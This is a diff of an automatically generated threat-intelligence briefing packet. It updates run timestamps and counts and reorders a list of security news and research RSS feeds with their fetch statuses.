@@ -1,15 +1,15 @@
 # PHANTOMSignal Briefing Packet
 
-- Generated: 2026-12-09T17:09:35.684548+00:00
+- Generated: 2026-12-09T17:51:12.908263+00:00
 - Lookback hours: 168
 - Lookback human: 7 days
 - Total feeds: 175
 - Feeds OK: 160
-- Total items in window: 691
-- Total clusters raw: 319
+- Total items in window: 694
+- Total clusters raw: 320
 - Total clusters in packet: 80
-- Dropped low score: 124
-- Dropped overflow: 115
+- Dropped low score: 123
+- Dropped overflow: 117
 
 ## Cohort metadata
 
@@ -85,31 +85,31 @@
 
 ## Feed status
 
-- **CrowdStrike** (threat_research_primary)
-  - URL: https://www.crowdstrike.com/blog/feed/
-  - Status: ok
-  - Item count: 10
-  - In window count: 0
-- **Microsoft Threat Intelligence** (threat_research_primary)
-  - URL: https://www.microsoft.com/en-us/security/blog/topic/threat-intelligence/feed/
-  - Status: ok
-  - Item count: 10
-  - In window count: 2
-- **Microsoft Security Blog** (threat_research_primary)
-  - URL: https://www.microsoft.com/en-us/security/blog/feed/
-  - Status: ok
-  - Item count: 10
-  - In window count: 3
-- **Unit 42** (threat_research_primary)
-  - URL: https://unit42.paloaltonetworks.com/feed/
-  - Status: ok
-  - Item count: 15
-  - In window count: 3
 - **SentinelOne Labs** (threat_research_primary)
   - URL: https://www.sentinelone.com/labs/feed/
   - Status: ok
   - Item count: 10
   - In window count: 0
+- **CrowdStrike** (threat_research_primary)
+  - URL: https://www.crowdstrike.com/blog/feed/
+  - Status: ok
+  - Item count: 10
+  - In window count: 0
+- **Unit 42** (threat_research_primary)
+  - URL: https://unit42.paloaltonetworks.com/feed/
+  - Status: ok
+  - Item count: 15
+  - In window count: 4
+- **Microsoft Security Blog** (threat_research_primary)
+  - URL: https://www.microsoft.com/en-us/security/blog/feed/
+  - Status: ok
+  - Item count: 10
+  - In window count: 3
+- **Microsoft Threat Intelligence** (threat_research_primary)
+  - URL: https://www.microsoft.com/en-us/security/blog/topic/threat-intelligence/feed/
+  - Status: ok
+  - Item count: 10
+  - In window count: 2
 - **Sekoia** (threat_research_primary)
   - URL: https://blog.sekoia.io/feed/
   - Status: fetch_error
@@ -120,13 +120,13 @@
   - Status: ok
   - Item count: 25
   - In window count: 0
+- **Recorded Future** (threat_research_primary)
+  - URL: https://www.recordedfuture.com/feed
+  - Status: ok
+  - Item count: 50
+  - In window count: 5
 - **Citizen Lab** (threat_research_primary)
   - URL: https://citizenlab.ca/feed/
-  - Status: ok
-  - Item count: 10
-  - In window count: 2
-- **Kaspersky Securelist** (threat_research_primary)
-  - URL: https://securelist.com/feed/
   - Status: ok
   - Item count: 10
   - In window count: 2
@@ -135,18 +135,28 @@
   - Status: ok
   - Item count: 15
   - In window count: 3
+- **Kaspersky Securelist** (threat_research_primary)
+  - URL: https://securelist.com/feed/
+  - Status: ok
+  - Item count: 10
+  - In window count: 2
 - **ESET WeLiveSecurity** (threat_research_primary)
   - URL: https://www.welivesecurity.com/en/rss/feed/
   - Status: ok
   - Item count: 100
+  - In window count: 0
+- **Forcepoint X-Labs** (threat_research_primary)
+  - URL: http://feeds.feedburner.com/forcepoint/YTuM
+  - Status: ok
+  - Item count: 10
   - In window count: 0
 - **Cisco Talos** (threat_research_primary)
   - URL: https://feeds.feedburner.com/feedburner/Talos
   - Status: ok
   - Item count: 15
   - In window count: 3
-- **Forcepoint X-Labs** (threat_research_primary)
-  - URL: http://feeds.feedburner.com/forcepoint/YTuM
+- **Nettitude Labs** (threat_research_primary)
+  - URL: http://feeds.feedburner.com/NettitudeLabs
   - Status: ok
   - Item count: 10
   - In window count: 0
@@ -155,36 +165,31 @@
   - Status: ok
   - Item count: 9
   - In window count: 0
-- **Nettitude Labs** (threat_research_primary)
-  - URL: http://feeds.feedburner.com/NettitudeLabs
-  - Status: ok
-  - Item count: 10
-  - In window count: 0
 - **Volexity** (threat_research_primary)
   - URL: https://www.volexity.com/feed/
   - Status: ok
   - Item count: 10
   - In window count: 0
-- **Recorded Future** (threat_research_primary)
-  - URL: https://www.recordedfuture.com/feed
-  - Status: ok
-  - Item count: 50
-  - In window count: 5
 - **NETSCOUT ASERT** (threat_research_primary)
   - URL: https://www.netscout.com/rss.xml
   - Status: ok
   - Item count: 50
   - In window count: 3
-- **Malwarebytes Blog** (threat_research_primary)
-  - URL: https://blog.malwarebytes.com/feed/
-  - Status: ok
-  - Item count: 20
-  - In window count: 14
 - **Intezer** (threat_research_primary)
   - URL: https://www.intezer.com/feed/
   - Status: parse_error
   - Item count: 0
   - In window count: 0
+- **Gen Digital** (threat_research_primary)
+  - URL: https://www.gendigital.com/blog/rss/v1/blogs/rss.xml
+  - Status: ok
+  - Item count: 10
+  - In window count: 2
+- **Malwarebytes Blog** (threat_research_primary)
+  - URL: https://blog.malwarebytes.com/feed/
+  - Status: ok
+  - Item count: 20
+  - In window count: 14
 - **LevelBlue** (threat_research_primary)
   - URL: https://www.levelblue.com/blogs/levelblue-blog/rss.xml
   - Status: ok
@@ -195,35 +200,30 @@
   - Status: parse_error
   - Item count: 0
   - In window count: 0
-- **Gen Digital** (threat_research_primary)
-  - URL: https://www.gendigital.com/blog/rss/v1/blogs/rss.xml
-  - Status: ok
-  - Item count: 10
-  - In window count: 2
-- **Cybereason Blog** (threat_research_primary)
-  - URL: https://www.cybereason.com/blog/rss.xml
-  - Status: parse_error
-  - Item count: 0
-  - In window count: 0
 - **Epic Turla - The Lost Reports** (threat_research_primary)
   - URL: https://feeds.feedburner.com/EpicTurla-TheLostReports?format=xml
   - Status: ok
   - Item count: 4
+  - In window count: 0
+- **Cybereason Blog** (threat_research_primary)
+  - URL: https://www.cybereason.com/blog/rss.xml
+  - Status: parse_error
+  - Item count: 0
   - In window count: 0
 - **Cofense Blog** (threat_research_primary)
   - URL: https://cofense.com/feed/
   - Status: ok
   - Item count: 12
   - In window count: 1
-- **Lab52** (threat_research_primary)
-  - URL: https://feeds.feedburner.com/Lab52?format=xml
-  - Status: ok
-  - Item count: 6
-  - In window count: 0
 - **G Data SecurityBlog** (threat_research_primary)
   - URL: https://feeds.feedburner.com/GDataSecurityblogEnglish?format=xml
   - Status: ok
   - Item count: 10
+  - In window count: 0
+- **Lab52** (threat_research_primary)
+  - URL: https://feeds.feedburner.com/Lab52?format=xml
+  - Status: ok
+  - Item count: 6
   - In window count: 0
 - **Symantec Threat Intelligence (Broadcom)** (threat_research_primary)
   - URL: https://sed-cms.broadcom.com/rss/v1/blogs/rss.xml/221
@@ -235,116 +235,116 @@
   - Status: ok
   - Item count: 21
   - In window count: 0
-- **EclecticIQ** (threat_research_primary)
-  - URL: https://blog.eclecticiq.com/rss.xml
+- **Objective-See** (threat_research_primary)
+  - URL: https://objective-see.com/rss.xml
   - Status: ok
-  - Item count: 10
+  - Item count: 100
   - In window count: 0
 - **Infoblox** (threat_research_primary)
   - URL: https://blogs.infoblox.com/feed/
   - Status: parse_error
   - Item count: 0
   - In window count: 0
-- **Bitdefender Labs** (threat_research_primary)
-  - URL: https://www.bitdefender.com/nuxt/api/en-us/rss/labs/
+- **EclecticIQ** (threat_research_primary)
+  - URL: https://blog.eclecticiq.com/rss.xml
   - Status: ok
-  - Item count: 15
-  - In window count: 0
-- **Objective-See** (threat_research_primary)
-  - URL: https://objective-see.com/rss.xml
-  - Status: ok
-  - Item count: 100
+  - Item count: 10
   - In window count: 0
 - **Silent Push** (threat_research_primary)
   - URL: https://www.silentpush.com/feed/
   - Status: ok
   - Item count: 10
   - In window count: 7
-- **NCSC UK** (government_authoritative)
-  - URL: https://www.ncsc.gov.uk/api/1/services/v1/all-rss-feed.xml
+- **Bitdefender Labs** (threat_research_primary)
+  - URL: https://www.bitdefender.com/nuxt/api/en-us/rss/labs/
   - Status: ok
-  - Item count: 20
-  - In window count: 3
+  - Item count: 15
+  - In window count: 0
 - **ASEC Blog - AhnLab** (threat_research_primary)
   - URL: https://asec.ahnlab.com/en/feed/
   - Status: ok
   - Item count: 30
   - In window count: 3
-- **Okta - Threat Intelligence** (threat_research_primary)
-  - URL: https://www.okta.com/blog/threat-intelligence.rss
+- **NCSC UK** (government_authoritative)
+  - URL: https://www.ncsc.gov.uk/api/1/services/v1/all-rss-feed.xml
   - Status: ok
-  - Item count: 15
-  - In window count: 2
-- **ANY.RUN** (threat_research_primary)
-  - URL: https://any.run/cybersecurity-blog/feed/
-  - Status: ok
-  - Item count: 10
-  - In window count: 4
-- **BAE Systems Threat Research** (threat_research_primary)
-  - URL: http://baesystemsai.blogspot.com/feeds/posts/default?alt=rss
-  - Status: ok
-  - Item count: 15
-  - In window count: 0
+  - Item count: 20
+  - In window count: 3
 - **Canadian Centre for Cyber Security** (government_authoritative)
   - URL: https://www.cyber.gc.ca/api/cccs/rss/v1/get?feed=alerts_advisories&lang=en
   - Status: ok
   - Item count: 50
   - In window count: 26
-- **CERT-UA** (government_authoritative)
-  - URL: https://cert.gov.ua/api/articles/rss
+- **Okta - Threat Intelligence** (threat_research_primary)
+  - URL: https://www.okta.com/blog/threat-intelligence.rss
   - Status: ok
-  - Item count: 9
+  - Item count: 15
+  - In window count: 2
+- **BAE Systems Threat Research** (threat_research_primary)
+  - URL: http://baesystemsai.blogspot.com/feeds/posts/default?alt=rss
+  - Status: ok
+  - Item count: 15
   - In window count: 0
+- **ANY.RUN** (threat_research_primary)
+  - URL: https://any.run/cybersecurity-blog/feed/
+  - Status: ok
+  - Item count: 10
+  - In window count: 4
 - **SANS Internet Storm Center** (government_authoritative)
   - URL: https://isc.sans.edu/rssfeed_full.xml
   - Status: ok
   - Item count: 10
   - In window count: 10
+- **CERT-UA** (government_authoritative)
+  - URL: https://cert.gov.ua/api/articles/rss
+  - Status: ok
+  - Item count: 9
+  - In window count: 0
 - **German BfV (Verfassungsschutz)** (government_authoritative)
   - URL: https://www.verfassungsschutz.de/SiteGlobals/Functions/RSSNewsFeed/AlleMeldungen.xml
   - Status: parse_error
   - Item count: 0
-  - In window count: 0
-- **FBI IC3 Industry Alerts** (government_authoritative)
-  - URL: https://www.ic3.gov/rssIndustry.xml
-  - Status: ok
-  - Item count: 5
-  - In window count: 1
-- **Palo Alto Networks Security Advisories** (vendor_security_advisories)
-  - URL: https://security.paloaltonetworks.com/rss.xml
-  - Status: ok
-  - Item count: 25
   - In window count: 0
 - **Group-IB Blog** (threat_research_primary)
   - URL: https://feeds.feedburner.com/group-ib/gZDC?format=xml
   - Status: ok
   - Item count: 100
   - In window count: 0
-- **Rockwell Security Advisories** (vendor_security_advisories)
-  - URL: https://www.rockwellautomation.com/bin/rss/security-advisories.xml
-  - Status: parse_error
-  - Item count: 0
-  - In window count: 0
 - **JPCERT/CC Blog** (government_authoritative)
   - URL: https://blogs.jpcert.or.jp/en/atom.xml
   - Status: ok
   - Item count: 15
   - In window count: 2
+- **FBI IC3 Industry Alerts** (government_authoritative)
+  - URL: https://www.ic3.gov/rssIndustry.xml
+  - Status: ok
+  - Item count: 5
+  - In window count: 1
+- **Rockwell Security Advisories** (vendor_security_advisories)
+  - URL: https://www.rockwellautomation.com/bin/rss/security-advisories.xml
+  - Status: parse_error
+  - Item count: 0
+  - In window count: 0
+- **Palo Alto Networks Security Advisories** (vendor_security_advisories)
+  - URL: https://security.paloaltonetworks.com/rss.xml
+  - Status: ok
+  - Item count: 25
+  - In window count: 0
 - **Dr.Web** (threat_research_primary)
   - URL: https://news.drweb.com/rss/get/?c=23
   - Status: ok
   - Item count: 20
-  - In window count: 0
-- **McAfee Securing Tomorrow** (threat_research_primary)
-  - URL: https://www.mcafee.com/blogs/feed
-  - Status: fetch_error
-  - Item count: 0
   - In window count: 0
 - **CERT Poland** (government_authoritative)
   - URL: https://www.cert.pl/en/feed/
   - Status: ok
   - Item count: 100
   - In window count: 4
+- **McAfee Securing Tomorrow** (threat_research_primary)
+  - URL: https://www.mcafee.com/blogs/feed
+  - Status: fetch_error
+  - Item count: 0
+  - In window count: 0
 - **PortSwigger Research** (offensive_vulnerability_research)
   - URL: https://portswigger.net/research/rss
   - Status: ok
@@ -355,61 +355,56 @@
   - Status: parse_error
   - Item count: 0
   - In window count: 0
-- **AWS Security Bulletins** (vendor_security_advisories)
-  - URL: https://aws.amazon.com/security/security-bulletins/rss/feed/
+- **GitHub Security Lab** (offensive_vulnerability_research)
+  - URL: https://github.blog/category/security/feed/
   - Status: ok
-  - Item count: 27
-  - In window count: 5
+  - Item count: 10
+  - In window count: 4
 - **Fortinet PSIRT** (vendor_security_advisories)
   - URL: https://filestore.fortinet.com/fortiguard/rss/ir.xml
   - Status: ok
   - Item count: 50
   - In window count: 0
-- **GitHub Security Lab** (offensive_vulnerability_research)
-  - URL: https://github.blog/category/security/feed/
+- **AWS Security Bulletins** (vendor_security_advisories)
+  - URL: https://aws.amazon.com/security/security-bulletins/rss/feed/
   - Status: ok
-  - Item count: 10
-  - In window count: 3
-- **Google Cloud Threat Intelligence** (threat_research_primary)
-  - URL: https://cloudblog.withgoogle.com/topics/threat-intelligence/rss/
-  - Status: ok
-  - Item count: 20
-  - In window count: 0
+  - Item count: 27
+  - In window count: 5
 - **Assetnote** (offensive_vulnerability_research)
   - URL: https://www.assetnote.io/resources/research/rss.xml
   - Status: ok
   - Item count: 78
-  - In window count: 0
-- **watchTowr Labs** (offensive_vulnerability_research)
-  - URL: https://labs.watchtowr.com/rss/
-  - Status: ok
-  - Item count: 15
   - In window count: 0
 - **Red Canary** (detection_response_operations)
   - URL: https://redcanary.com/feed/
   - Status: ok
   - Item count: 10
   - In window count: 0
-- **Exploit-DB** (offensive_vulnerability_research)
-  - URL: https://www.exploit-db.com/rss.xml
-  - Status: ok
-  - Item count: 50
-  - In window count: 0
 - **CISA Advisories** (government_authoritative)
   - URL: https://www.cisa.gov/cybersecurity-advisories/all.xml
   - Status: ok
   - Item count: 30
   - In window count: 12
+- **Exploit-DB** (offensive_vulnerability_research)
+  - URL: https://www.exploit-db.com/rss.xml
+  - Status: ok
+  - Item count: 50
+  - In window count: 0
+- **watchTowr Labs** (offensive_vulnerability_research)
+  - URL: https://labs.watchtowr.com/rss/
+  - Status: ok
+  - Item count: 15
+  - In window count: 0
+- **Google Cloud Threat Intelligence** (threat_research_primary)
+  - URL: https://cloudblog.withgoogle.com/topics/threat-intelligence/rss/
+  - Status: ok
+  - Item count: 20
+  - In window count: 0
 - **The DFIR Report** (detection_response_operations)
   - URL: https://thedfirreport.com/feed/
   - Status: ok
   - Item count: 10
   - In window count: 0
-- **TrustedSec** (detection_response_operations)
-  - URL: https://www.trustedsec.com/feed/
-  - Status: ok
-  - Item count: 10
-  - In window count: 1
 - **Calif Blog** (offensive_vulnerability_research)
   - URL: https://blog.calif.io/feed
   - Status: ok
@@ -420,6 +415,16 @@
   - Status: ok
   - Item count: 10
   - In window count: 0
+- **TrustedSec** (detection_response_operations)
+  - URL: https://www.trustedsec.com/feed/
+  - Status: ok
+  - Item count: 10
+  - In window count: 1
+- **Proofpoint Threat Insight** (detection_response_operations)
+  - URL: https://www.proofpoint.com/us/rss.xml
+  - Status: ok
+  - Item count: 10
+  - In window count: 1
 - **Active Countermeasures** (detection_response_operations)
   - URL: https://www.activecountermeasures.com/feed/
   - Status: ok
@@ -430,23 +435,13 @@
   - Status: ok
   - Item count: 50
   - In window count: 7
-- **Proofpoint Threat Insight** (detection_response_operations)
-  - URL: https://www.proofpoint.com/us/rss.xml
-  - Status: ok
-  - Item count: 10
-  - In window count: 1
 - **SpecterOps** (detection_response_operations)
   - URL: https://medium.com/feed/specter-ops-posts
   - Status: ok
   - Item count: 10
   - In window count: 0
-- **Sophos X-Ops** (detection_response_operations)
-  - URL: https://news.sophos.com/en-us/category/threat-research/feed/
-  - Status: ok
-  - Item count: 15
-  - In window count: 2
-- **Security Risk Advisors** (detection_response_operations)
-  - URL: https://sra.io/feed/
+- **Arctic Wolf** (detection_response_operations)
+  - URL: https://arcticwolf.com/feed/
   - Status: ok
   - Item count: 10
   - In window count: 10
@@ -455,11 +450,21 @@
   - Status: ok
   - Item count: 20
   - In window count: 4
-- **Arctic Wolf** (detection_response_operations)
-  - URL: https://arcticwolf.com/feed/
+- **Sucuri Blog** (detection_response_operations)
+  - URL: https://blog.sucuri.net/feed
+  - Status: ok
+  - Item count: 11
+  - In window count: 2
+- **Security Risk Advisors** (detection_response_operations)
+  - URL: https://sra.io/feed/
   - Status: ok
   - Item count: 10
   - In window count: 10
+- **Sophos X-Ops** (detection_response_operations)
+  - URL: https://news.sophos.com/en-us/category/threat-research/feed/
+  - Status: ok
+  - Item count: 15
+  - In window count: 2
 - **Trail of Bits** (offensive_vulnerability_research)
   - URL: https://blog.trailofbits.com/feed/
   - Status: ok
@@ -470,38 +475,43 @@
   - Status: ok
   - Item count: 10
   - In window count: 5
-- **Sucuri Blog** (detection_response_operations)
-  - URL: https://blog.sucuri.net/feed
-  - Status: ok
-  - Item count: 11
-  - In window count: 2
-- **Datadog Security Labs** (cloud_identity_infrastructure)
-  - URL: https://securitylabs.datadoghq.com/rss/feed.xml
-  - Status: ok
-  - Item count: 30
-  - In window count: 1
 - **Huntress** (detection_response_operations)
   - URL: https://www.huntress.com/blog/rss.xml
   - Status: ok
   - Item count: 100
   - In window count: 7
+- **Datadog Security Labs** (cloud_identity_infrastructure)
+  - URL: https://securitylabs.datadoghq.com/rss/feed.xml
+  - Status: ok
+  - Item count: 30
+  - In window count: 1
 - **Google Project Zero** (offensive_vulnerability_research)
   - URL: https://googleprojectzero.blogspot.com/feeds/posts/default
   - Status: ok
   - Item count: 10
   - In window count: 0
+- **Sysdig** (detection_response_operations)
+  - URL: https://sysdig.com/feed/
+  - Status: ok
+  - Item count: 100
+  - In window count: 6
 - **Orca Security Research** (cloud_identity_infrastructure)
   - URL: https://orca.security/resources/blog/feed/
   - Status: ok
   - Item count: 10
   - In window count: 8
-- **Permiso Security** (cloud_identity_infrastructure)
-  - URL: https://permiso.io/blog/rss.xml
+- **AWS Security Blog** (cloud_identity_infrastructure)
+  - URL: https://aws.amazon.com/blogs/security/feed/
+  - Status: ok
+  - Item count: 20
+  - In window count: 7
+- **JUMPSEC** (detection_response_operations)
+  - URL: https://www.jumpsec.com/feed/
   - Status: ok
   - Item count: 10
   - In window count: 0
-- **JUMPSEC** (detection_response_operations)
-  - URL: https://www.jumpsec.com/feed/
+- **Permiso Security** (cloud_identity_infrastructure)
+  - URL: https://permiso.io/blog/rss.xml
   - Status: ok
   - Item count: 10
   - In window count: 0
@@ -515,53 +525,23 @@
   - Status: ok
   - Item count: 100
   - In window count: 5
-- **Sysdig** (detection_response_operations)
-  - URL: https://sysdig.com/feed/
-  - Status: ok
-  - Item count: 100
-  - In window count: 6
-- **AWS Security Blog** (cloud_identity_infrastructure)
-  - URL: https://aws.amazon.com/blogs/security/feed/
-  - Status: ok
-  - Item count: 20
-  - In window count: 7
 - **Microsoft Security Update Guide** (vendor_security_advisories)
   - URL: https://api.msrc.microsoft.com/update-guide/rss
   - Status: ok
   - Item count: 100
   - In window count: 100
-- **Protect AI** (ai_security_agentic_risk)
-  - URL: https://protectai.com/blog/rss.xml
-  - Status: parse_error
-  - Item count: 0
+- **Cloudflare Radar** (cloud_identity_infrastructure)
+  - URL: https://blog.cloudflare.com/tag/cloudflare-radar/rss/
+  - Status: ok
+  - Item count: 20
   - In window count: 0
 - **Cloudflare Security** (cloud_identity_infrastructure)
   - URL: https://blog.cloudflare.com/tag/security/rss/
   - Status: ok
   - Item count: 20
   - In window count: 1
-- **Wiz Research** (cloud_identity_infrastructure)
-  - URL: https://www.wiz.io/feed/rss.xml
-  - Status: ok
-  - Item count: 100
-  - In window count: 8
-- **Cloudflare Radar** (cloud_identity_infrastructure)
-  - URL: https://blog.cloudflare.com/tag/cloudflare-radar/rss/
-  - Status: ok
-  - Item count: 20
-  - In window count: 0
-- **Chainalysis** (ransomware_ecrime_financial_crime)
-  - URL: https://www.chainalysis.com/blog/feed/
-  - Status: ok
-  - Item count: 10
-  - In window count: 3
-- **Google DeepMind Blog** (ai_security_agentic_risk)
-  - URL: https://deepmind.google/blog/rss.xml
-  - Status: ok
-  - Item count: 100
-  - In window count: 1
-- **Coveware** (ransomware_ecrime_financial_crime)
-  - URL: https://www.coveware.com/blog?format=rss
+- **Protect AI** (ai_security_agentic_risk)
+  - URL: https://protectai.com/blog/rss.xml
   - Status: parse_error
   - Item count: 0
   - In window count: 0
@@ -570,46 +550,66 @@
   - Status: ok
   - Item count: 10
   - In window count: 2
-- **Interconnects** (ai_security_agentic_risk)
-  - URL: https://www.interconnects.ai/feed
-  - Status: ok
-  - Item count: 20
-  - In window count: 2
-- **GreyNoise** (cloud_identity_infrastructure)
-  - URL: https://www.greynoise.io/blog/rss.xml
+- **Google DeepMind Blog** (ai_security_agentic_risk)
+  - URL: https://deepmind.google/blog/rss.xml
   - Status: ok
   - Item count: 100
-  - In window count: 2
-- **BankInfoSecurity** (ransomware_ecrime_financial_crime)
-  - URL: https://www.bankinfosecurity.com/rss-feeds
+  - In window count: 1
+- **Wiz Research** (cloud_identity_infrastructure)
+  - URL: https://www.wiz.io/feed/rss.xml
   - Status: ok
-  - Item count: 20
+  - Item count: 100
+  - In window count: 8
+- **Chainalysis** (ransomware_ecrime_financial_crime)
+  - URL: https://www.chainalysis.com/blog/feed/
+  - Status: ok
+  - Item count: 10
+  - In window count: 3
+- **Coveware** (ransomware_ecrime_financial_crime)
+  - URL: https://www.coveware.com/blog?format=rss
+  - Status: parse_error
+  - Item count: 0
   - In window count: 0
 - **Simon Willison** (ai_security_agentic_risk)
   - URL: https://simonwillison.net/atom/everything/
   - Status: ok
   - Item count: 30
   - In window count: 24
-- **Intel 471** (ransomware_ecrime_financial_crime)
-  - URL: https://intel471.com/blog/feed
+- **GreyNoise** (cloud_identity_infrastructure)
+  - URL: https://www.greynoise.io/blog/rss.xml
   - Status: ok
-  - Item count: 50
+  - Item count: 100
+  - In window count: 2
+- **Interconnects** (ai_security_agentic_risk)
+  - URL: https://www.interconnects.ai/feed
+  - Status: ok
+  - Item count: 20
+  - In window count: 2
+- **BankInfoSecurity** (ransomware_ecrime_financial_crime)
+  - URL: https://www.bankinfosecurity.com/rss-feeds
+  - Status: ok
+  - Item count: 20
   - In window count: 0
 - **The Record** (cyber_news_breach_reporting)
   - URL: https://therecord.media/feed
   - Status: ok
   - Item count: 5
   - In window count: 5
-- **Google Cloud Security** (cloud_identity_infrastructure)
-  - URL: https://cloudblog.withgoogle.com/rss/
+- **Intel 471** (ransomware_ecrime_financial_crime)
+  - URL: https://intel471.com/blog/feed
   - Status: ok
-  - Item count: 20
-  - In window count: 20
+  - Item count: 50
+  - In window count: 0
 - **BleepingComputer** (cyber_news_breach_reporting)
   - URL: https://www.bleepingcomputer.com/feed/
   - Status: ok
   - Item count: 15
   - In window count: 15
+- **Google Cloud Security** (cloud_identity_infrastructure)
+  - URL: https://cloudblog.withgoogle.com/rss/
+  - Status: ok
+  - Item count: 20
+  - In window count: 20
 - **AI Snake Oil** (ai_security_agentic_risk)
   - URL: https://www.aisnakeoil.com/feed
   - Status: ok
@@ -620,41 +620,36 @@
   - Status: ok
   - Item count: 10
   - In window count: 10
-- **CyberScoop** (cyber_news_breach_reporting)
-  - URL: https://cyberscoop.com/feed/
-  - Status: ok
-  - Item count: 10
-  - In window count: 10
 - **Cyble** (ransomware_ecrime_financial_crime)
   - URL: https://cyble.com/feed/
   - Status: ok
   - Item count: 10
   - In window count: 5
+- **CyberScoop** (cyber_news_breach_reporting)
+  - URL: https://cyberscoop.com/feed/
+  - Status: ok
+  - Item count: 10
+  - In window count: 10
 - **Team Cymru** (ransomware_ecrime_financial_crime)
   - URL: https://www.team-cymru.com/post/rss.xml
   - Status: ok
   - Item count: 100
   - In window count: 1
-- **Help Net Security** (cyber_news_breach_reporting)
-  - URL: https://www.helpnetsecurity.com/feed/
-  - Status: ok
-  - Item count: 10
-  - In window count: 10
 - **Dark Reading** (cyber_news_breach_reporting)
   - URL: https://www.darkreading.com/rss.xml
   - Status: ok
   - Item count: 50
-  - In window count: 25
+  - In window count: 26
 - **Cyber Security News** (cyber_news_breach_reporting)
   - URL: https://cybersecuritynews.com/feed/
   - Status: parse_error
   - Item count: 0
   - In window count: 0
-- **Ars Technica - Security** (cyber_news_breach_reporting)
-  - URL: https://arstechnica.com/tag/security/feed/
+- **Help Net Security** (cyber_news_breach_reporting)
+  - URL: https://www.helpnetsecurity.com/feed/
   - Status: ok
-  - Item count: 20
-  - In window count: 1
+  - Item count: 10
+  - In window count: 10
 - **Flashpoint** (ransomware_ecrime_financial_crime)
   - URL: https://flashpoint.io/blog/feed/
   - Status: ok
@@ -665,16 +660,11 @@
   - Status: ok
   - Item count: 10
   - In window count: 10
-- **Deutsche Telekom** (cyber_news_breach_reporting)
-  - URL: https://www.telekom.com/service/rss/1714/feed.rss
+- **Ars Technica - Security** (cyber_news_breach_reporting)
+  - URL: https://arstechnica.com/tag/security/feed/
   - Status: ok
-  - Item count: 0
-  - In window count: 0
-- **Crisis Group** (policy_strategy_geopolitics)
-  - URL: https://www.crisisgroup.org/rss
-  - Status: ok
-  - Item count: 0
-  - In window count: 0
+  - Item count: 20
+  - In window count: 1
 - **WIRED - Security** (cyber_news_breach_reporting)
   - URL: https://www.wired.com/feed/category/security/latest/rss
   - Status: ok
@@ -685,18 +675,8 @@
   - Status: ok
   - Item count: 0
   - In window count: 0
-- **Security Affairs** (cyber_news_breach_reporting)
-  - URL: https://securityaffairs.com/feed
-  - Status: ok
-  - Item count: 10
-  - In window count: 10
-- **The Hacker News** (cyber_news_breach_reporting)
-  - URL: https://feeds.feedburner.com/TheHackersNews
-  - Status: ok
-  - Item count: 50
-  - In window count: 50
-- **Foreign Affairs - Geopolitics** (policy_strategy_geopolitics)
-  - URL: https://www.foreignaffairs.com/feeds/topic/Geopolitics/rss.xml
+- **Crisis Group** (policy_strategy_geopolitics)
+  - URL: https://www.crisisgroup.org/rss
   - Status: ok
   - Item count: 0
   - In window count: 0
@@ -705,18 +685,38 @@
   - Status: ok
   - Item count: 10
   - In window count: 3
+- **Security Affairs** (cyber_news_breach_reporting)
+  - URL: https://securityaffairs.com/feed
+  - Status: ok
+  - Item count: 10
+  - In window count: 10
 - **United Nations News** (policy_strategy_geopolitics)
   - URL: https://news.un.org/feed/subscribe/en/news/all/rss.xml
   - Status: ok
   - Item count: 0
   - In window count: 0
-- **Infosecurity Magazine** (cyber_news_breach_reporting)
-  - URL: https://www.infosecurity-magazine.com/rss/news/
+- **Foreign Affairs - Geopolitics** (policy_strategy_geopolitics)
+  - URL: https://www.foreignaffairs.com/feeds/topic/Geopolitics/rss.xml
   - Status: ok
-  - Item count: 100
-  - In window count: 26
+  - Item count: 0
+  - In window count: 0
 - **Morning Brew** (cyber_news_breach_reporting)
   - URL: https://www.morningbrew.com/feed
+  - Status: ok
+  - Item count: 1
+  - In window count: 1
+- **Deutsche Telekom** (cyber_news_breach_reporting)
+  - URL: https://www.telekom.com/service/rss/1714/feed.rss
+  - Status: ok
+  - Item count: 0
+  - In window count: 0
+- **The Hacker News** (cyber_news_breach_reporting)
+  - URL: https://feeds.feedburner.com/TheHackersNews
+  - Status: ok
+  - Item count: 50
+  - In window count: 50
+- **Al Jazeera English** (policy_strategy_geopolitics)
+  - URL: https://www.aljazeera.com/xml/rss/all.xml
   - Status: ok
   - Item count: 1
   - In window count: 1
@@ -725,45 +725,45 @@
   - Status: ok
   - Item count: 0
   - In window count: 0
-- **Al Jazeera English** (policy_strategy_geopolitics)
-  - URL: https://www.aljazeera.com/xml/rss/all.xml
-  - Status: ok
-  - Item count: 1
-  - In window count: 1
-- **The New York Times - World** (policy_strategy_geopolitics)
-  - URL: https://rss.nytimes.com/services/xml/rss/nyt/World.xml
-  - Status: ok
-  - Item count: 1
-  - In window count: 1
 - **Embrace the Red** (ai_security_agentic_risk)
   - URL: https://embracethered.com/blog/index.xml
   - Status: ok
   - Item count: 100
   - In window count: 0
-- **US Congressional Hearings** (policy_strategy_geopolitics)
-  - URL: https://www.govinfo.gov/rss/chrg.xml
+- **Infosecurity Magazine** (cyber_news_breach_reporting)
+  - URL: https://www.infosecurity-magazine.com/rss/news/
   - Status: ok
-  - Item count: 2
-  - In window count: 0
-- **The Guardian - World** (policy_strategy_geopolitics)
-  - URL: https://www.theguardian.com/world/rss
+  - Item count: 100
+  - In window count: 26
+- **The New York Times - World** (policy_strategy_geopolitics)
+  - URL: https://rss.nytimes.com/services/xml/rss/nyt/World.xml
   - Status: ok
-  - Item count: 2
-  - In window count: 2
-- **Russia Decoded - Podcast** (policy_strategy_geopolitics)
-  - URL: https://media.rss.com/russian-news-decoded/feed.xml
-  - Status: ok
-  - Item count: 0
-  - In window count: 0
+  - Item count: 1
+  - In window count: 1
 - **South China Morning Post** (policy_strategy_geopolitics)
   - URL: https://www.scmp.com/rss/91/feed/
   - Status: ok
   - Item count: 1
   - In window count: 1
+- **The Guardian - World** (policy_strategy_geopolitics)
+  - URL: https://www.theguardian.com/world/rss
+  - Status: ok
+  - Item count: 2
+  - In window count: 2
 - **Geopolitical Futures** (policy_strategy_geopolitics)
   - URL: https://geopoliticalfutures.com/feed/
   - Status: ok
   - Item count: 0
+  - In window count: 0
+- **Russia Decoded - Podcast** (policy_strategy_geopolitics)
+  - URL: https://media.rss.com/russian-news-decoded/feed.xml
+  - Status: ok
+  - Item count: 0
+  - In window count: 0
+- **US Congressional Hearings** (policy_strategy_geopolitics)
+  - URL: https://www.govinfo.gov/rss/chrg.xml
+  - Status: ok
+  - Item count: 2
   - In window count: 0
 - **ReliefWeb** (policy_strategy_geopolitics)
   - URL: https://reliefweb.int/updates/rss.xml?advanced-search=%28PC121%29
@@ -775,48 +775,33 @@
   - Status: ok
   - Item count: 10
   - In window count: 10
